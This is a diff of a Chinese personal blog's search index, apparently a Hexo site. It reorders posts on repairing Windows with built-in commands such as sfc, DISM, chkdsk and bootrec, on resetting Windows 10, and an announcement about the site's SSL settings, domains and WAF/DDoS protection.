+</ol>
+<p><img data-src="https://image.wawacm.com/wawacdn/202201271826742.png" alt="" /></p>
+<p>5. 在开始菜单栏搜索 powershell ，同样右键以管理员身份运行；在命令提示符下键入以下命令：</p>
+<figure class="highlight plain"><table><tr><td class="code"><pre><span class="line">DISM.exe &#x2F;Online &#x2F;Cleanup-image &#x2F;Restorehealth</span><br></pre></td></tr></table></figure>
+<p>回车即可；</p>
+<p><img data-src="https://image.wawacm.com/wawacdn/202201271912416.png" alt="" /></p>
+<h1 id="其他修复"><a class="anchor" href="#其他修复">#</a> 其他修复</h1>
+<p>其他修复命令 (在 CMD 下使用，以下命令仅修复特定系统错误)</p>
+<p>(1) 检查引导是否损坏的命令：</p>
+<figure class="highlight plain"><table><tr><td class="code"><pre><span class="line">bcdedit &#x2F;enum</span><br></pre></td></tr></table></figure>
+<p>(2) 找到坏扇区并恢复可读取的信息的命令：</p>
+<figure class="highlight plain"><table><tr><td class="code"><pre><span class="line">chkdsk &#x2F;r</span><br></pre></td></tr></table></figure>
+<p>(4) 修复 Windows 10 的主引导记录并重建 BCD 配置文件的命令：</p>
+<figure class="highlight plain"><table><tr><td class="code"><pre><span class="line">BOOTREC &#x2F;SCANOS</span><br><span class="line"></span><br><span class="line">BOOTREC &#x2F;FIXMBR</span><br><span class="line"></span><br><span class="line">BOOTREC &#x2F;FIXBOOT</span><br><span class="line"></span><br><span class="line">BOOTREC &#x2F;REBUILDBCD</span><br><span class="line"></span><br><span class="line"></span><br></pre></td></tr></table></figure>
+]]></content>
+      <categories>
+        <category>计算机科学</category>
+      </categories>
+      <tags>
+        <tag>系统</tag>
+      </tags>
+  </entry>
+  <entry>
+    <title>公告-2022/1/27</title>
+    <url>/2022/01/27/%E5%85%AC%E5%91%8A-2022-1-27/</url>
+    <content><![CDATA[<h1 id="1网站ssl安全"><a class="anchor" href="#1网站ssl安全">#</a> 1. 网站 SSL 安全</h1>
+<p>娃娃团队现在开始对旗下的所有静态网站，考虑到访问速度原因，解除网站 SSL 强制跳转 (并不代表不启用 SSL)；</p>
+<p>动态网站按照惯例强制跳转，并且采用最新的 SSL 加密方式；</p>
+<h1 id="2问答关闭"><a class="anchor" href="#2问答关闭">#</a> 2. 问答关闭</h1>
+<p>问答系统由于用户访问较少以及提问方式复杂等原因，于现在开始正式关站，全部线路暂停访问。</p>
+<h1 id="3云黑系统"><a class="anchor" href="#3云黑系统">#</a> 3. 云黑系统</h1>
+<p>娃娃团队于 2020/1/24 正式上线<span class="exturl" data-url="aHR0cHM6Ly9jaGVhdC53YXdhY20uY29tLw==">云黑系统</span></p>
+<h1 id="4境外与境内网站公布"><a class="anchor" href="#4境外与境内网站公布">#</a> 4. 境外与境内网站公布</h1>
+<p>娃娃团队考虑到中国大陆境内采取 ICP 备案，且路由线路问题，采取境内外分线分域名模式。</p>
+<p>娃娃团队官方博客：</p>
+<p><span class="exturl" data-url="aHR0cDovL2Jsb2cud2F3YWNtLmNvbS8=">境内线路</span></p>
+<p><a href="http://blog.wxl.pw/">境外线路</a></p>
+<p>官网:</p>
+<p><span class="exturl" data-url="aHR0cDovL29zLndhd2FjbS5jb20v">境内线路</span></p>
+<p><span class="exturl" data-url="aHR0cDovL3d3dy55YXZhLnB3Lw==">境外线路</span></p>
+<p>其他网站无影响；</p>
+<h1 id="5网站防御"><a class="anchor" href="#5网站防御">#</a> 5. 网站防御</h1>
+<p>娃娃团队对 sec，love，cheat 等网站加入了 WAF 防御</p>
+<p>海外采取 CF PRO 版加回原 WAF 中间节点加源站主机云锁防御</p>
+<p>国内采取融合 CDN 加回原 WAF 中间节点加源站主机安全狗防御</p>
+<p>SEC 的 CC 防御测试：95M DDOS 防御测试 (因加入了 CDN 仅测试源站):150G</p>
+<p>love 的 CC 防御测试：5M DDOS 防御测试 (因加入了 CDN 仅测试源站):10G</p>
+<p>cheat 的 CC 防御测试：30M DDOS 防御测试 (因加入了 CDN 仅测试源站):10G</p>
+<p><span class="exturl" data-url="aHR0cDovL3d3dy55YXZhLnB3">www.yava.pw</span> 、 <span class="exturl" data-url="aHR0cDovL2Fib3V0Lndhd2FjbS5jb20=">about.wawacm.com</span>、<span class="exturl" data-url="aHR0cDovL3JhbmRvbXBhc3Mud2F3YWNtLmNvbQ==">randompass.wawacm.com</span>、<span class="exturl" data-url="aHR0cDovL2ltYWdlY29tcHJlc3Npb24ud2F3YWNtLmNvbQ==">imagecompression.wawacm.com</span>、blog.wxl.pw 无视任何攻击；</p>
+]]></content>
   </entry>
   <entry>
     <title>关闭系统更新</title>
@@ -2731,95 +3150,6 @@
       </categories>
       <tags>
         <tag>线路</tag>
-      </tags>
-  </entry>
-  <entry>
-    <title>公告-2022/1/27</title>
-    <url>/2022/01/27/%E5%85%AC%E5%91%8A-2022-1-27/</url>
-    <content><![CDATA[<h1 id="1网站ssl安全"><a class="anchor" href="#1网站ssl安全">#</a> 1. 网站 SSL 安全</h1>
-<p>娃娃团队现在开始对旗下的所有静态网站，考虑到访问速度原因，解除网站 SSL 强制跳转 (并不代表不启用 SSL)；</p>
-<p>动态网站按照惯例强制跳转，并且采用最新的 SSL 加密方式；</p>
-<h1 id="2问答关闭"><a class="anchor" href="#2问答关闭">#</a> 2. 问答关闭</h1>
-<p>问答系统由于用户访问较少以及提问方式复杂等原因，于现在开始正式关站，全部线路暂停访问。</p>
-<h1 id="3云黑系统"><a class="anchor" href="#3云黑系统">#</a> 3. 云黑系统</h1>
-<p>娃娃团队于 2020/1/24 正式上线<span class="exturl" data-url="aHR0cHM6Ly9jaGVhdC53YXdhY20uY29tLw==">云黑系统</span></p>
-<h1 id="4境外与境内网站公布"><a class="anchor" href="#4境外与境内网站公布">#</a> 4. 境外与境内网站公布</h1>
-<p>娃娃团队考虑到中国大陆境内采取 ICP 备案，且路由线路问题，采取境内外分线分域名模式。</p>
-<p>娃娃团队官方博客：</p>
-<p><span class="exturl" data-url="aHR0cDovL2Jsb2cud2F3YWNtLmNvbS8=">境内线路</span></p>
-<p><a href="http://blog.wxl.pw/">境外线路</a></p>
-<p>官网:</p>
-<p><span class="exturl" data-url="aHR0cDovL29zLndhd2FjbS5jb20v">境内线路</span></p>
-<p><span class="exturl" data-url="aHR0cDovL3d3dy55YXZhLnB3Lw==">境外线路</span></p>
-<p>其他网站无影响；</p>
-<h1 id="5网站防御"><a class="anchor" href="#5网站防御">#</a> 5. 网站防御</h1>
-<p>娃娃团队对 sec，love，cheat 等网站加入了 WAF 防御</p>
-<p>海外采取 CF PRO 版加回原 WAF 中间节点加源站主机云锁防御</p>
-<p>国内采取融合 CDN 加回原 WAF 中间节点加源站主机安全狗防御</p>
-<p>SEC 的 CC 防御测试：95M DDOS 防御测试 (因加入了 CDN 仅测试源站):150G</p>
-<p>love 的 CC 防御测试：5M DDOS 防御测试 (因加入了 CDN 仅测试源站):10G</p>
-<p>cheat 的 CC 防御测试：30M DDOS 防御测试 (因加入了 CDN 仅测试源站):10G</p>
-<p><span class="exturl" data-url="aHR0cDovL3d3dy55YXZhLnB3">www.yava.pw</span> 、 <span class="exturl" data-url="aHR0cDovL2Fib3V0Lndhd2FjbS5jb20=">about.wawacm.com</span>、<span class="exturl" data-url="aHR0cDovL3JhbmRvbXBhc3Mud2F3YWNtLmNvbQ==">randompass.wawacm.com</span>、<span class="exturl" data-url="aHR0cDovL2ltYWdlY29tcHJlc3Npb24ud2F3YWNtLmNvbQ==">imagecompression.wawacm.com</span>、blog.wxl.pw 无视任何攻击；</p>
-]]></content>
-  </entry>
-  <entry>
-    <title>修复系统</title>
-    <url>/2022/01/27/%E4%BF%AE%E5%A4%8D%E7%B3%BB%E7%BB%9F/</url>
-    <content><![CDATA[<h1 id="一般电脑修复"><a class="anchor" href="#一般电脑修复">#</a> 一般电脑修复</h1>
-<p><img data-src="https://image.wawacm.com/wawacdn/202201271820838.png" alt="" /></p>
-<p>1. 单击开始菜单栏，输入 CMD，然后右键命令提示符，选择以管理员身份运行；</p>
-<p><img data-src="https://image.wawacm.com/wawacdn/202201271825151.png" alt="" /></p>
-<ol start="2">
-<li>
-<p>在命令提示符框中输入：</p>
-<figure class="highlight plain"><table><tr><td class="code"><pre><span class="line">sfc&#x2F;scannow</span><br></pre></td></tr></table></figure>
-<p>（可直接复制粘贴）。</p>
-</li>
-<li>
-<p>然后回车；</p>
-</li>
-<li>
-<p>等待大约 5 分钟的样子，如果系统有错误文件，就能检测并修复系统中出错的文件；</p>
-</li>
-</ol>
-<p><img data-src="https://image.wawacm.com/wawacdn/202201271826742.png" alt="" /></p>
-<p>5. 在开始菜单栏搜索 powershell ，同样右键以管理员身份运行；在命令提示符下键入以下命令：</p>
-<figure class="highlight plain"><table><tr><td class="code"><pre><span class="line">DISM.exe &#x2F;Online &#x2F;Cleanup-image &#x2F;Restorehealth</span><br></pre></td></tr></table></figure>
-<p>回车即可；</p>
-<p><img data-src="https://image.wawacm.com/wawacdn/202201271912416.png" alt="" /></p>
-<h1 id="其他修复"><a class="anchor" href="#其他修复">#</a> 其他修复</h1>
-<p>其他修复命令 (在 CMD 下使用，以下命令仅修复特定系统错误)</p>
-<p>(1) 检查引导是否损坏的命令：</p>
-<figure class="highlight plain"><table><tr><td class="code"><pre><span class="line">bcdedit &#x2F;enum</span><br></pre></td></tr></table></figure>
-<p>(2) 找到坏扇区并恢复可读取的信息的命令：</p>
-<figure class="highlight plain"><table><tr><td class="code"><pre><span class="line">chkdsk &#x2F;r</span><br></pre></td></tr></table></figure>
-<p>(4) 修复 Windows 10 的主引导记录并重建 BCD 配置文件的命令：</p>
-<figure class="highlight plain"><table><tr><td class="code"><pre><span class="line">BOOTREC &#x2F;SCANOS</span><br><span class="line"></span><br><span class="line">BOOTREC &#x2F;FIXMBR</span><br><span class="line"></span><br><span class="line">BOOTREC &#x2F;FIXBOOT</span><br><span class="line"></span><br><span class="line">BOOTREC &#x2F;REBUILDBCD</span><br><span class="line"></span><br><span class="line"></span><br></pre></td></tr></table></figure>
-]]></content>
-      <categories>
-        <category>计算机科学</category>
-      </categories>
-      <tags>
-        <tag>系统</tag>
-      </tags>
-  </entry>
-  <entry>
-    <title>win10系统重置教程(可进入系统)</title>
-    <url>/2022/01/26/win10%E7%B3%BB%E7%BB%9F%E9%87%8D%E7%BD%AE%E6%95%99%E7%A8%8B-%E5%8F%AF%E8%BF%9B%E5%85%A5%E7%B3%BB%E7%BB%9F/</url>
-    <content><![CDATA[<p><strong>键盘按 WIN+I 打开 WIn10/11 的系统设置；</strong></p>
-<p><img data-src="https://image.wawacm.com/wawacdn/202201262122194.png" alt="" /></p>
-<p>这边以 WIn11 设置为例，不影响教程；</p>
-<p><img data-src="https://image.wawacm.com/wawacdn/202201262124833.png" alt="" /></p>
-<p><strong>左上角搜索栏搜索 “重置”，并点击重置此电脑；</strong></p>
-<p>然后点重置此电脑 / 初始化，即可。</p>
-<p>建议选择保留文件重置，否则您的电脑文件会消失哦！</p>
-<p>但重要文件还是建议备份一下的！</p>
-]]></content>
-      <categories>
-        <category>计算机科学</category>
-      </categories>
-      <tags>
-        <tag>重置</tag>
       </tags>
   </entry>
 </search>
